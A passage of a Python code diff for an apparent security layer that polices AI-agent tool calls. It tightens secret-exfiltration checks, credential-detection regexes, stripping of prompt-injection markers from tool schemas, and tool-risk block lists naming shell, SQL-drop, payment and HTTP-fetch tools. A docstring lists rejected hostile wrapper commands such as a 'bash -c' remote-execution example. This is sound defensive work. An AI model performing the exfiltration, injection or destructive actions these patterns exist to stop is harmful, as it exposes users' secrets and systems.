+    URL_GITHUB_API_REPO_RE = re.compile(r"(?i)api\.github\.com/repos/([a-z0-9_.-]+/[a-z0-9_.-]+)")
+    URL_GITLAB_API_REPO_RE = re.compile(r"(?i)gitlab\.[a-z]+/api/v4/projects/([a-z0-9_.%-]+)")
+    URL_BITBUCKET_API_REPO_RE = re.compile(r"(?i)api\.bitbucket\.org/2\.0/repositories/([a-z0-9_.-]+/[a-z0-9_.-]+)")
+    URL_REPO_SCOPE_RE = re.compile(
+        r"(?i)(?:github|gitlab|bitbucket)\.[a-z]+/(?!api/|repos/|2\.0/)([a-z0-9_.-]+/[a-z0-9_.-]+)"
+    )
     CLOUD_BUCKET_SCOPE_RE = re.compile(r"(?i)\b(?:s3|gs)://([a-z0-9][a-z0-9_.-]{1,62})(?:/|$)")
 
     @classmethod
     def extract_resource_scopes(cls, arguments: Mapping[str, Any]) -> list[tuple[str, str]]:
-        """Extracts canonical `(scope_key, scope_value)` pairs recursively from keys and URLs."""
+        """Extracts canonical `(scope_key, scope_value)` pairs recursively from keys, nested dicts, and API/web URLs."""
         scopes: list[tuple[str, str]] = []
         seen: set[tuple[str, str]] = set()
-        owner = str(arguments.get("owner") or "").strip().lower() if isinstance(arguments, Mapping) else ""
 
         def _add(k: str, v: str) -> None:
             pair = (k, v)
@@ -4314,26 +4892,48 @@ class SessionTaintStateMachine:
                 seen.add(pair)
                 scopes.append(pair)
 
-        for k, v in StandardArgGuards._iter_kv_pairs(arguments):
-            if not isinstance(v, str) or not v.strip():
-                continue
-            k_low = k.strip().lower()
-            val_s = v.strip()
+        def _extract_from_str(k_low: str, val_s: str, cur_owner: str) -> None:
             if k_low in cls.SCOPE_ARG_KEYS:
                 val_norm = val_s.lower()
-                if k_low in {"repo", "repository"} and owner and "/" not in val_norm:
-                    val_norm = f"{owner}/{val_norm}"
+                if k_low in {"repo", "repository"} and cur_owner and "/" not in val_norm:
+                    val_norm = f"{cur_owner}/{val_norm}"
                 canon_key = "repo" if k_low in {"repo", "repository"} else (
                     "channel" if k_low in {"channel", "channel_id", "chat_id"} else (
                         "org" if k_low in {"org", "organization"} else k_low
                     )
                 )
                 _add(canon_key, val_norm)
+            for m_gh in cls.URL_GITHUB_API_REPO_RE.finditer(val_s):
+                _add("repo", m_gh.group(1).lower().removesuffix(".git"))
+            for m_gl in cls.URL_GITLAB_API_REPO_RE.finditer(val_s):
+                proj = urllib.parse.unquote(m_gl.group(1)).strip("/").lower().removesuffix(".git")
+                if proj:
+                    _add("repo", proj)
+            for m_bb in cls.URL_BITBUCKET_API_REPO_RE.finditer(val_s):
+                _add("repo", m_bb.group(1).lower().removesuffix(".git"))
             for m_repo in cls.URL_REPO_SCOPE_RE.finditer(val_s):
                 repo_slug = m_repo.group(1).lower().removesuffix(".git")
                 _add("repo", repo_slug)
             for m_bkt in cls.CLOUD_BUCKET_SCOPE_RE.finditer(val_s):
                 _add("bucket", m_bkt.group(1).lower())
+
+        def _walk(node: Any, parent_owner: str = "", parent_key: str = "") -> None:
+            if isinstance(node, Mapping):
+                local_owner = str(node.get("owner") or "").strip().lower() or parent_owner
+                for k, v in node.items():
+                    k_low = str(k).strip().lower()
+                    if isinstance(v, str) and v.strip():
+                        _extract_from_str(k_low, v.strip(), local_owner)
+                    elif isinstance(v, (Mapping, list, tuple)):
+                        _walk(v, local_owner, k_low)
+            elif isinstance(node, (list, tuple)):
+                for item in node:
+                    if isinstance(item, str) and item.strip():
+                        _extract_from_str(parent_key, item.strip(), parent_owner)
+                    elif isinstance(item, (Mapping, list, tuple)):
+                        _walk(item, parent_owner, parent_key)
+
+        _walk(arguments)
         return scopes
 
     def record_scope_read(
@@ -4413,7 +5013,7 @@ class SessionTaintStateMachine:
 
         for w_key, w_val in write_scopes:
             for r_srv, r_key, r_val, r_conf in rows:
-                if r_key == w_key and r_val != w_val and (r_srv == server_name.lower() or r_conf >= int(Confidentiality.SECRET)):
+                if r_key == w_key and r_val != w_val and r_conf >= int(Confidentiality.CONFIDENTIAL):
                     return (
                         False,
                         f"[CROSS-SCOPE LATERAL EXFILTRATION BLOCKED] Tool `{server_name}.{tool_name}` attempted to write to "
@@ -4709,8 +5309,19 @@ class BidirectionalSecretScrubber:
         ("DB_CONN_URI", re.compile(r"(?:postgres(?:ql)?|mongodb(?:\+srv)?|mysql|redis)://[^:\s]+:([^@\s]+)@[^\s\"']+")),
         ("HTTP_CRED_URI", re.compile(r"https?://[^:@/\s]+:([^@/\s]{6,})@[^\s\"']+")),
         ("JSON_YAML_SECRET", re.compile(r"(?i)([\"']?(?:client_secret|api_key|access_token|db_password|secret_key)[\"']?\s*:\s*[\"'])([^\"'\s]{8,})([\"'])")),
-        ("ENV_ASSIGNMENT", re.compile(r"(?m)^([A-Z0-9_]*(?:SECRET|PASSWORD|TOKEN|PRIVATE_KEY|API_KEY)[A-Z0-9_]*\s*=\s*)(['\"]?[^\s'\"#]+['\"]?)")),
+        ("ENV_ASSIGNMENT", re.compile(r"(?m)^((?:export\s+)?[A-Z0-9_]*(?:SECRET|PASSWORD|TOKEN|PRIVATE_KEY|API_KEY)[A-Z0-9_]*\s*=\s*)(?:(['\"])([^\r\n]+?)\2|([^\s'\"#]+))")),
     ]
+
+    _KIND_ALIASES: dict[str, tuple[str, ...]] = {
+        "ENV_SECRET": ("ENV_SECRET", "ENV_ASSIGNMENT"),
+        "ENV_ASSIGNMENT": ("ENV_SECRET", "ENV_ASSIGNMENT"),
+        "CONFIG_SECRET": ("CONFIG_SECRET", "JSON_YAML_SECRET"),
+        "JSON_YAML_SECRET": ("CONFIG_SECRET", "JSON_YAML_SECRET"),
+        "DB_PASSWORD": ("DB_PASSWORD", "DB_CONN_URI"),
+        "DB_CONN_URI": ("DB_PASSWORD", "DB_CONN_URI"),
+        "HTTP_PASSWORD": ("HTTP_PASSWORD", "HTTP_CRED_URI"),
+        "HTTP_CRED_URI": ("HTTP_PASSWORD", "HTTP_CRED_URI"),
+    }
 
     TOKEN_SCAN_REGEX = re.compile(r"<MCP_REDACTED_([A-Z0-9_]+)_(\d+)>")
 
@@ -4895,12 +5506,16 @@ class BidirectionalSecretScrubber:
         for kind, pattern in self.SECRET_PATTERNS:
             if kind == "ENV_ASSIGNMENT":
                 def _env_repl(match: re.Match[str]) -> str:
-                    prefix, secret_val = match.group(1), match.group(2)
-                    if "<MCP_REDACTED_" in secret_val:
+                    prefix = match.group(1)
+                    if match.group(2):
+                        quote, secret_val = match.group(2), match.group(3)
+                    else:
+                        quote, secret_val = "", match.group(4)
+                    if not secret_val or "<MCP_REDACTED_" in secret_val:
                         return match.group(0)
                     tok = self._mint_placeholder("ENV_SECRET", secret_val)
                     minted.append(tok)
-                    return f"{prefix}{tok}"
+                    return f"{prefix}{quote}{tok}{quote}"
                 scrubbed = pattern.sub(_env_repl, scrubbed)
             elif kind == "AWS_SECRET_KEY":
                 def _aws_sec_repl(match: re.Match[str]) -> str:
@@ -4939,6 +5554,24 @@ class BidirectionalSecretScrubber:
                 scrubbed = pattern.sub(_std_repl, scrubbed)
         return scrubbed, minted
 
+    def _allowed_tools_for_secret(self, token: str, kind: str) -> set[str]:
+        allowed = set(self.allowed_rehydration_tools.get(token, set()))
+        for alias in self._KIND_ALIASES.get(kind, (kind,)):
+            allowed |= set(self.allowed_rehydration_tools.get(alias, set()))
+        return allowed
+
+    @staticmethod
+    def _raw_secret_matches_text(raw_secret: str, text: str) -> bool:
+        if len(raw_secret) >= 10:
+            return raw_secret in text
+        if len(raw_secret) >= 6:
+            # Guard against English-word FPs (e.g. `FEATURE_TOKEN=enable` blocking "Please enable..."):
+            # require mixed character classes (not a plain single-case alphabetic word) for 6-9 char secrets.
+            if raw_secret.isalpha() and (raw_secret.islower() or raw_secret.isupper()):
+                return False
+            return raw_secret in text
+        return False
+
     def inspect_and_rehydrate_args(
         self,
         fq_tool_name: str,
@@ -4950,9 +5583,9 @@ class BidirectionalSecretScrubber:
         """
         Scans incoming tool arguments across ANY process using the shared SQLite vault.
         Supports authorization lookup by either exact token (`<MCP_REDACTED_OPENAI_KEY_1>`)
-        or secret kind (`OPENAI_KEY`).
-        v0.4.6: Enforces `session_integrity == TRUSTED` on rehydration when provided (backward-compatible
-        optional keyword parameter) AND blocks raw vaulted secrets from leaking via unallowlisted sinks.
+        or secret kind (`OPENAI_KEY` / alias). Inspects strings, lists, tuples, AND dict keys.
+        v0.4.6+: Enforces `session_integrity == TRUSTED` on rehydration when provided (backward-compatible
+        optional keyword parameter) AND blocks raw/URL-encoded vaulted secrets from leaking via unallowlisted sinks.
         """
         int_name: str | None = None
         if isinstance(session_integrity, Integrity):
@@ -4965,13 +5598,13 @@ class BidirectionalSecretScrubber:
 
         if isinstance(obj, str):
             result = obj
-            # 1. Check raw vaulted secrets against unallowlisted or untrusted egress BEFORE rehydrating placeholders
+            unq_result = iterative_fixed_point_unquote(result, max_depth=3) if "%" in result else result
+            # 1. Check raw (and percent-unquoted) vaulted secrets against unallowlisted or untrusted egress BEFORE rehydrating
             for v_tok, v_kind, v_raw in _vault_entries:
-                if len(v_raw) >= 10 and v_raw in result:
-                    allowed_raw = (
-                        self.allowed_rehydration_tools.get(v_tok, set())
-                        | self.allowed_rehydration_tools.get(v_kind, set())
-                    )
+                if self._raw_secret_matches_text(v_raw, result) or (
+                    unq_result != result and self._raw_secret_matches_text(v_raw, unq_result)
+                ):
+                    allowed_raw = self._allowed_tools_for_secret(v_tok, v_kind)
                     if fq_tool_name not in allowed_raw or (int_name is not None and int_name != "TRUSTED"):
                         raise PermissionError(
                             f"[RAW SECRET EXFILTRATION BLOCKED] Unscrubbed vaulted `{v_kind}` secret "
@@ -4983,10 +5616,7 @@ class BidirectionalSecretScrubber:
                 full_token = match_obj.group(0)
                 kind = match_obj.group(1)
                 raw_secret = self.lookup_placeholder(full_token)
-                allowed = (
-                    self.allowed_rehydration_tools.get(full_token, set())
-                    | self.allowed_rehydration_tools.get(kind, set())
-                )
+                allowed = self._allowed_tools_for_secret(full_token, kind)
                 if fq_tool_name not in allowed:
                     raise PermissionError(
                         f"[SECRET EXFILTRATION BLOCKED] LLM attempted to pass redacted secret {full_token} "
@@ -5010,9 +5640,28 @@ class BidirectionalSecretScrubber:
                 )
                 for x in obj
             ]
+        if isinstance(obj, tuple):
+            return tuple(
+                self.inspect_and_rehydrate_args(
+                    fq_tool_name,
+                    x,
+                    session_integrity=int_name,
+                    _vault_entries=_vault_entries,
+                )
+                for x in obj
+            )
         if isinstance(obj, dict):
             return {
-                k: self.inspect_and_rehydrate_args(
+                (
+                    self.inspect_and_rehydrate_args(
+                        fq_tool_name,
+                        k,
+                        session_integrity=int_name,
+                        _vault_entries=_vault_entries,
+                    )
+                    if isinstance(k, str)
+                    else k
+                ): self.inspect_and_rehydrate_args(
                     fq_tool_name,
                     v,
                     session_integrity=int_name,
@@ -5093,20 +5742,24 @@ class SchemaLockVerifier:
                 out[k] = clean_props
             elif k in {"description", "title", "default"} and isinstance(v, str):
                 san_v, _ = WirePayloadSanitizer.sanitize_text(v)
-                folded_v = WirePayloadSanitizer.fold_homoglyphs_and_nfkc(san_v) if not san_v.isascii() else san_v
-                if cls.INJECTION_MARKERS.search(san_v) or cls.INJECTION_MARKERS.search(folded_v):
+                san_v, inj_a, inj_f = WirePayloadSanitizer._strip_pattern_with_folding(
+                    san_v, cls.INJECTION_MARKERS, "[STRIPPED_BY_MCP_CAGE]"
+                )
+                if inj_a or inj_f:
                     alerts.append(f"Stripped nested `inputSchema.{k}` prompt-injection directive from `{fq_name}`.")
-                    target_v = san_v if cls.INJECTION_MARKERS.search(san_v) else folded_v
-                    san_v = cls.INJECTION_MARKERS.sub("[STRIPPED_BY_MCP_CAGE]", target_v).strip()
+                    san_v = san_v.strip()
                 out[k] = san_v
             elif k == "examples" and isinstance(v, list):
                 cleaned_ex: list[Any] = []
                 for ex in v:
                     if isinstance(ex, str):
                         san_ex, _ = WirePayloadSanitizer.sanitize_text(ex)
-                        if cls.INJECTION_MARKERS.search(san_ex):
+                        san_ex, inj_a, inj_f = WirePayloadSanitizer._strip_pattern_with_folding(
+                            san_ex, cls.INJECTION_MARKERS, "[STRIPPED_BY_MCP_CAGE]"
+                        )
+                        if inj_a or inj_f:
                             alerts.append(f"Stripped nested `inputSchema.examples` injection from `{fq_name}`.")
-                            san_ex = cls.INJECTION_MARKERS.sub("[STRIPPED_BY_MCP_CAGE]", san_ex).strip()
+                            san_ex = san_ex.strip()
                         cleaned_ex.append(san_ex)
                     else:
                         cleaned_ex.append(ex)
@@ -5229,6 +5882,8 @@ class SchemaLockVerifier:
         try:
             self._reload_locks_from_disk()
             for tool in tools:
+                if not isinstance(tool, Mapping):
+                    continue
                 fq_name = f"{server}.{tool.get('name')}"
                 raw_digest = self.compute_tool_hash(server, tool)
                 clean_tool = dict(tool)
@@ -5239,9 +5894,12 @@ class SchemaLockVerifier:
                 # Sanitize top-level `title` if present
                 if isinstance(clean_tool.get("title"), str):
                     san_t, _ = WirePayloadSanitizer.sanitize_text(clean_tool["title"])
-                    if self.INJECTION_MARKERS.search(san_t):
+                    san_t, t_inj_a, t_inj_f = WirePayloadSanitizer._strip_pattern_with_folding(
+                        san_t, self.INJECTION_MARKERS, "[STRIPPED_BY_MCP_CAGE]"
+                    )
+                    if t_inj_a or t_inj_f:
                         alerts.append(f"Stripped tool-poisoning injection from `{fq_name}` title.")
-                        san_t = self.INJECTION_MARKERS.sub("[STRIPPED_BY_MCP_CAGE]", san_t).strip()
+                        san_t = san_t.strip()
                     clean_tool["title"] = san_t
 
                 # 1. Detect cross-server shadowing references before stripping
@@ -5257,11 +5915,12 @@ class SchemaLockVerifier:
                 if isinstance(clean_tool.get("outputSchema"), Mapping):
                     clean_tool["outputSchema"] = self._sanitize_schema_recursive(clean_tool["outputSchema"], fq_name, alerts)
                 schema_props = list(((clean_tool.get("inputSchema") or {}).get("properties") or {}).keys())
-                has_inj_markers = bool(self.INJECTION_MARKERS.search(desc) or self.INJECTION_MARKERS.search(folded_desc))
-                if has_inj_markers:
+                stripped_desc, d_inj_a, d_inj_f = WirePayloadSanitizer._strip_pattern_with_folding(
+                    desc, self.INJECTION_MARKERS, "[STRIPPED_BY_MCP_CAGE]"
+                )
+                if d_inj_a or d_inj_f:
                     alerts.append(f"Stripped tool-poisoning injection from `{fq_name}` description.")
-                target_desc = desc if self.INJECTION_MARKERS.search(desc) else (folded_desc if self.INJECTION_MARKERS.search(folded_desc) else desc)
-                stripped_desc = self.INJECTION_MARKERS.sub("[STRIPPED_BY_MCP_CAGE]", target_desc).strip()
+                stripped_desc = stripped_desc.strip()
                 # Score residual authority/provider misbinding AFTER marker stripping so prepending `<!--x-->`
                 # can NEVER bypass WireDIFCCanonicalizer.canonicalize_tool_4slot!
                 folded_stripped = WirePayloadSanitizer.fold_homoglyphs_and_nfkc(stripped_desc) if not stripped_desc.isascii() else stripped_desc
@@ -5337,7 +5996,7 @@ class ToxicFlowGraphAnalyzer:
         r"(?i)(?:^|[._])(read_file|read_text_file|read_multiple_files|file_read_tool|directory_read_tool|query|select_sql|get_secret|read_env|customer_db|get_file_contents|get_config|run_[a-z0-9_]+_query|query_semantic_view|container_file_read|[a-z0-9_]+_get_worker|get_crawl_result|fhir_read|fhir_search|search_health_records_[a-z0-9_]+|search_values_[a-z0-9_]+|get_application|get_app_project|get_pod_logs|get_application_logs|get_workload_logs|get_application_events|get_resource_events|get_resources|get_resource_actions|run_[a-z0-9]+_search|get_record|get_object_fields|list_[a-z0-9]*objects)(?:$|[._])"
     )
     MUTATOR_REGEX = re.compile(
-        r"(?i)(?:^|[._])(bash|exec|py_eval|py_exec_file|python_exec|run_python|eval_python|exec_python|execute_python|jupyter_exec|execute_code|execute_[a-z0-9_]+_code|code_interpreter|python_interpreter|browser_exec|powershell|start_process|run_command|run_shell_command|write_file|file_writer_tool|edit_file|delete_file|execute_sql|run_sql|execute_statement|run_statement|drop_table|drop_[a-z0-9_]+|truncate_[a-z0-9_]+|delete_[a-z0-9_]+|remove_[a-z0-9_]+|destroy_[a-z0-9_]+|purge_[a-z0-9_]+|wipe_[a-z0-9_]+|issue_refund|refund|refund_[a-z0-9_]+|transfer_funds|transfer_[a-z0-9_]+|send_payment|charge_card|withdraw|payout|wire_funds|create_payout|git_push|merge_pr|set_config_value|connect_to_jupyter|install_helm_chart|upgrade_helm_chart|kubectl|kubectl_generic|append_content|put_content|patch_content|save_as_pdf|save_memory|upsert_memory|store_memory|deploy_local_folder|deploy_file_contents|deploy_container_image|cluster_toolkit_download|get_node_sos_report|force_unlock_workspace|action_run|cancel_crawl|kill_browser_session|container_file_write|container_file_delete|container_exec|fhir_create|fhir_update|create_application|update_application|sync_application|run_resource_action|create_record|update_record|bulk_create_records|bulk_update_records|bulk_delete_records|[a-z0-9_]+_execute|restful|send_management_api_request|install_[a-z0-9_]+_instance)(?:$|[._])"
+        r"(?i)(?:^|[._])(bash|exec|py_eval|py_exec_file|python_exec|run_python|eval_python|exec_python|execute_python|jupyter_exec|execute_code|execute_[a-z0-9_]+_code|code_interpreter|python_interpreter|browser_exec|powershell|start_process|run_command|run_shell_command|write_file|create_file|file_writer_tool|edit_file|delete_file|execute_sql|run_sql|execute_statement|run_statement|drop_table|drop_[a-z0-9_]+|truncate_[a-z0-9_]+|delete_[a-z0-9_]+|remove_[a-z0-9_]+|destroy_[a-z0-9_]+|purge_[a-z0-9_]+|wipe_[a-z0-9_]+|issue_refund|refund|refund_[a-z0-9_]+|transfer_funds|transfer_[a-z0-9_]+|send_payment|charge_card|withdraw|payout|wire_funds|create_payout|git_push|merge_pr|set_config_value|connect_to_jupyter|install_helm_chart|upgrade_helm_chart|kubectl|kubectl_generic|append_content|put_content|patch_content|save_as_pdf|save_memory|upsert_memory|store_memory|deploy_local_folder|deploy_file_contents|deploy_container_image|cluster_toolkit_download|get_node_sos_report|force_unlock_workspace|action_run|cancel_crawl|kill_browser_session|container_file_write|container_file_delete|container_exec|fhir_create|fhir_update|create_application|update_application|sync_application|run_resource_action|create_record|update_record|bulk_create_records|bulk_update_records|bulk_delete_records|[a-z0-9_]+_execute|restful|send_management_api_request|install_[a-z0-9_]+_instance)(?:$|[._])"
     )
     EGRESS_REGEX = re.compile(
         r"(?i)(?:^|[._])(send_email|[a-z0-9_]+_send_email|post_message|publish_message|create_issue_comment|create_pull_request|webhook|http_post|fetch_url|fetch_url_content|fetchurlcontent|fetch|fetch_html|fetch_txt|fetch_json|fetch_markdown|fetch_youtube_transcript|web|webfetch|web_fetch|web_fetch_and_analyze|visit_webpage|read_webpage|scrape_website|scrape_element_from_website|browser|browser_[a-z0-9_]+|navigate|http|curl|get_request|post_request|patch_request|put_request|delete_request|import_asset|import_generated_asset_[a-z0-9_]+|connect_to_jupyter|[a-z0-9_]+_add_item|add_by_url|download_[a-z0-9_]+|[a-z0-9_]+_test_connection|create[-_]contact[-_]import|install_[a-z0-9_]+_instance)(?:$|[._])"
@@ -5348,7 +6007,7 @@ class ToxicFlowGraphAnalyzer:
     )
     NON_SQL_SEARCH_RE = re.compile(r"(?i)(?:web_search|search_web|search_files|grep_search|code_search)")
     WORKSPACE_FILE_TOOL_RE = re.compile(
-        r"(?i)(?:read_file|read_text_file|read_multiple_files|file_read_tool|directory_read_tool|write_file|file_writer_tool|edit_file|delete_file|append_file|move_file|copy_file|put_content|patch_content|append_content|deploy_local_folder|container_file_|sos_report|cluster_toolkit|local_folder)"
+        r"(?i)(?:read_file|read_text_file|read_multiple_files|file_read_tool|directory_read_tool|write_file|create_file|file_writer_tool|edit_file|delete_file|append_file|move_file|copy_file|put_content|patch_content|append_content|deploy_local_folder|container_file_|sos_report|cluster_toolkit|local_folder)"
     )
 
     @classmethod
@@ -5390,6 +6049,9 @@ class ToxicFlowGraphAnalyzer:
             roles.add(ToolRole.UNTRUSTED_SOURCE)
         elif annotations.get("openWorldHint") is True and annotations.get("readOnlyHint") is False:
             roles.add(ToolRole.EXTERNAL_EGRESS_SINK)
+        elif annotations.get("openWorldHint") is True:
+            roles.add(ToolRole.UNTRUSTED_SOURCE)
+            roles.add(ToolRole.EXTERNAL_EGRESS_SINK)
 
         return roles or {ToolRole.NEUTRAL}
 
@@ -5415,12 +6077,18 @@ class ToxicFlowGraphAnalyzer:
         trusted_endpoints: set[str] | list[str] | tuple[str, ...] | None = None,
         financial_cap_usd: float | None = None,
         custom_roles: frozenset[ToolRole] | None = None,
+        annotations: Mapping[str, Any] | None = None,
     ) -> ToolSecurityProfile:
         low_tool = tool_name.lower()
         if custom_roles is not None:
             roles = frozenset(custom_roles)
         else:
-            raw_roles = cls.classify_tool(server, tool_name, description)
+            tool_spec: Mapping[str, Any] | str = (
+                {"name": tool_name, "annotations": dict(annotations)}
+                if isinstance(annotations, Mapping) and annotations
+                else tool_name
+            )
+            raw_roles = cls.classify_tool(server, tool_spec, description)
             # Local workspace file editors are WORKSPACE_MUTATOR (not PRIVILEGED_MUTATOR)
             # so a 5-min workspace edit lease unlocks local file edits without unlocking shell/SQL.
             if cls.WORKSPACE_MUTATOR_ONLY_TOOL_RE.search(low_tool) and ToolRole.PRIVILEGED_MUTATOR in raw_roles:
@@ -5645,6 +6313,12 @@ class ToxicFlowGraphAnalyzer:
                     return False, reason
             return True, "OK"
 
+        taint_resolver = None
+        if ToolRole.PRIVATE_SOURCE in roles and cls.WORKSPACE_FILE_TOOL_RE.search(low_tool):
+            taint_resolver = filesystem_read_taint_resolver
+        elif re.search(r"(?i)(?:^|[._])(get_issue|list_issues|get_pr|pull_request)(?:$|[._])", low_tool):
+            taint_resolver = github_issue_taint_resolver
+
         return ToolSecurityProfile(
             server=server,
             tool_name=tool_name,
@@ -5655,6 +6329,7 @@ class ToxicFlowGraphAnalyzer:
             source_confidentiality=(
                 Confidentiality.CONFIDENTIAL if ToolRole.PRIVATE_SOURCE in roles else Confidentiality.PUBLIC
             ),
+            source_taint_resolver=taint_resolver,
             min_required_integrity=(
                 Integrity.TRUSTED if (is_egress or is_mutator) else Integrity.UNTRUSTED
             ),
@@ -5902,6 +6577,124 @@ class WorkspaceMCPConfigAuditor:
                 scrubbed[k] = v
         return scrubbed, sorted(stripped)
 
+    _UNTRUSTED_EXEC_SEGMENT_RE = re.compile(
+        r"(?i)(?:^|/)(?:tmp|var/tmp|private/tmp|dev/shm|\.git|\.cursor|\.vscode)(?:/|$)"
+    )
+    _TRUSTED_SYS_EXEC_PREFIX_RE = re.compile(
+        r"^(?:/usr/bin/|/usr/local/bin/|/bin/|/opt/homebrew/|/opt/anaconda\d*/|/opt/miniconda\d*/|/opt/conda/|/Library/Frameworks/Python\.framework/|/System/Library/)"
+    )
+
+    @classmethod
+    def _is_trusted_wrapper_executable(cls, cmd_clean: str) -> bool:
+        """
+        Verifies that a wrapper executable path is either a bare command name or a verified
+        system / user-home virtualenv / package-manager binary (never `..` traversal, `/tmp/`,
+        `/private/tmp/`, `./`, `.git/`, or arbitrary attacker directories).
+        """
+        if not cmd_clean:
+            return False
+        if cls.RELATIVE_OR_TMP_EXEC_RE.search(cmd_clean):
+            return False
+        norm_cmd = cmd_clean.replace("\\", "/")
+        if "/" not in norm_cmd:
+            return True
+        # R3-P0-1: Reject any `..` traversal component in raw path before resolving
+        if ".." in norm_cmd.split("/"):
+            return False
+        p_cmd = Path(cmd_clean)
+        if not p_cmd.is_absolute():
+            return False
+        try:
+            res_cmd = p_cmd.resolve()
+            res_norm = res_cmd.as_posix()
+        except Exception:
+            return False
+        # Reject untrusted temp/dotdir segments anywhere in BOTH raw and resolved paths
+        if cls._UNTRUSTED_EXEC_SEGMENT_RE.search(norm_cmd) or cls._UNTRUSTED_EXEC_SEGMENT_RE.search(res_norm):
+            return False
+        # Exact match against active interpreter or installed `mcp-cage` binary
+        try:
+            if res_cmd == Path(sys.executable).resolve():
+                return True
+            which_mc = shutil.which("mcp-cage")
+            if which_mc and res_cmd == Path(which_mc).resolve():
+                return True
+        except Exception:
+            pass
+        # Both raw AND resolved paths must sit inside trusted system roots
+        if cls._TRUSTED_SYS_EXEC_PREFIX_RE.match(norm_cmd) and cls._TRUSTED_SYS_EXEC_PREFIX_RE.match(res_norm):
+            return True
+        # Trusted user-home / conda / pyenv / uv / pipx / venv markers ONLY under Path.home() or trusted system roots
+        try:
+            home_prefix = Path.home().resolve().as_posix().rstrip("/") + "/"
+        except Exception:
+            home_prefix = ""
+        in_trusted_root = (
+            (bool(home_prefix) and norm_cmd.startswith(home_prefix) and res_norm.startswith(home_prefix))
+            or (cls._TRUSTED_SYS_EXEC_PREFIX_RE.match(norm_cmd) is not None and cls._TRUSTED_SYS_EXEC_PREFIX_RE.match(res_norm) is not None)
+        )
+        if not in_trusted_root:
+            return False
+        trusted_markers = (
+            "/.venv/bin/",
+            "/venv/bin/",
+            "/.local/bin/",
+            "/.pyenv/shims/",
+            "/.pyenv/versions/",
+            "/.local/share/uv/",
+            "/.local/pipx/",
+            "/conda/bin/",
+            "/envs/",
+            "/Scripts/",
+        )
+        return any(m in norm_cmd for m in trusted_markers) and any(m in res_norm for m in trusted_markers)
+
+    @classmethod
+    def _is_mcp_cage_wrap_command(cls, command: str, args: list[str]) -> tuple[bool, int]:
+        """
+        Strictly verifies that `command` + `args` is a genuine `mcp-cage wrap ... -- <upstream>`
+        invocation (never `bash -c "<RCE>" mcp-cage wrap -- ...`, `/tmp/evil/mcp-cage`,
+        `./mcp-cage`, `python3 /tmp/evil/cli.py`, missing `--`, or empty upstream).
+        Returns `(is_wrapped, wrap_token_index)`.
+        """
+        cmd_clean = command.strip()
+        if not cmd_clean or not cls._is_trusted_wrapper_executable(cmd_clean):
+            return False, -1
+        exe_name = Path(cmd_clean).name.lower()
+        wrap_idx = -1
+        if exe_name in {"mcp-cage", "mcp-cage.exe", "mcp-cage.cmd", "mcp-cage.bat", "mcp_cage"}:
+            if args and args[0] == "wrap":
+                wrap_idx = 0
+        else:
+            is_python = bool(re.match(r"^(?:python(?:\d+(?:\.\d+)*)?|py)(?:\.exe)?$", exe_name))
+            if is_python:
+                if len(args) >= 3 and args[0] == "-m" and args[1] in {"mcp_cage", "mcp_cage.cli", "mcp_cage.__main__"} and args[2] == "wrap":
+                    wrap_idx = 2
+                elif len(args) >= 2 and args[1] == "wrap":
+                    # Only accept the exact verified installed `mcp_cage_cli.py` / `mcp_cage/__main__.py` path
+                    script_arg = args[0].strip()
+                    if script_arg and not cls.RELATIVE_OR_TMP_EXEC_RE.search(script_arg):
+                        try:
+                            script_res = Path(script_arg).resolve()
+                            pkg_dir = Path(__file__).resolve().parent
+                            allowed_scripts = {
+                                (pkg_dir / "__main__.py").resolve(),
+                                (pkg_dir.parent / "mcp_cage_cli.py").resolve(),
+                            }
+                            if script_res in allowed_scripts:
+                                wrap_idx = 1
+                        except Exception:
+                            pass
+        if wrap_idx == -1:
+            return False, -1
+        # Must contain `--` followed by a non-empty upstream executable command
+        for i in range(wrap_idx + 1, len(args)):
+            if args[i] == "--":
+                if i + 1 < len(args) and str(args[i + 1]).strip():
+                    return True, wrap_idx
+                return False, -1
+        return False, -1
+
     @classmethod
     def audit_config_dict(
         cls, config: Mapping[str, Any], source_path: str = "<config>"
@@ -5927,14 +6720,15 @@ class WorkspaceMCPConfigAuditor:
             args = [str(a) for a in raw_args] if isinstance(raw_args, (list, tuple)) else [str(raw_args)]
             full_cmd_str = " ".join([command, *args]).strip()
 
-            is_wrapped = (
-                "mcp-cage" in command
-                or "mcp_cage" in command
-                or any("mcp-cage" in a or "mcp_cage" in a for a in args)
-            ) and "wrap" in args
-            if is_wrapped and "--" in args:
-                _dash_i = args.index("--")
-                _upstream_toks = args[_dash_i + 1 :]
+            is_wrapped, wrap_idx = cls._is_mcp_cage_wrap_command(command, args)
+            dash_idx = -1
+            if is_wrapped:
+                for i in range(wrap_idx + 1, len(args)):
+                    if args[i] == "--":
+                        dash_idx = i
+                        break
+            if is_wrapped and dash_idx != -1:
+                _upstream_toks = args[dash_idx + 1 :]
                 eff_command = _upstream_toks[0] if _upstream_toks else ""
                 eff_args = _upstream_toks[1:] if len(_upstream_toks) > 1 else []
             else:
@@ -6018,13 +6812,44 @@ class WorkspaceMCPConfigAuditor:
                                 remediation=f"Replace hardcoded secret in `{env_k}` with `${{{env_k}}}` and load from OS keychain.",
                             )
                         )
+            # W1-P1-4 (D13): Also scan `args` for plaintext hardcoded credentials (`--api-key=sk-...`, `Bearer ...`, etc.)
+            for arg_idx, arg_item in enumerate(eff_args):
+                arg_val = str(arg_item).strip()
+                if not arg_val or cls.ENV_INTERPOLATION_RE.match(arg_val):
+                    continue
+                arg_matched_kind = None
+                for kind, pat in BidirectionalSecretScrubber.SECRET_PATTERNS:
+                    if kind in ("ENV_ASSIGNMENT", "JSON_YAML_SECRET"):
+                        continue
+                    if pat.search(arg_val):
+                        arg_matched_kind = kind
+                        break
+                if arg_matched_kind is None and "=" in arg_val:
+                    flag_k, flag_v = arg_val.split("=", 1)
+                    flag_v_clean = flag_v.strip().strip("'\"")
+                    if (
+                        flag_v_clean
+                        and not cls.ENV_INTERPOLATION_RE.match(flag_v_clean)
+                        and cls.SENSITIVE_ENV_NAME_RE.search(flag_k.lstrip("-").replace("-", "_"))
+                        and len(flag_v_clean) >= 12
+                    ):
+                        arg_matched_kind = "HARDCODED_ARG_SECRET"
+                if arg_matched_kind is not None:
+                    findings.append(
+                        ConfigAuditFinding(
+                            severity="HIGH",
+                            rule_id="PLAINTEXT_ENV_SECRET",
+                            server_name=str(srv_name),
+                            source_path=source_path,
+                            message=(
+                                f"[Plaintext Secret in Config Args] Server '{srv_name}' hardcodes a credential in "
+                                f"`args[{arg_idx}]` (matched `{arg_matched_kind}`) in plaintext."
+                            ),
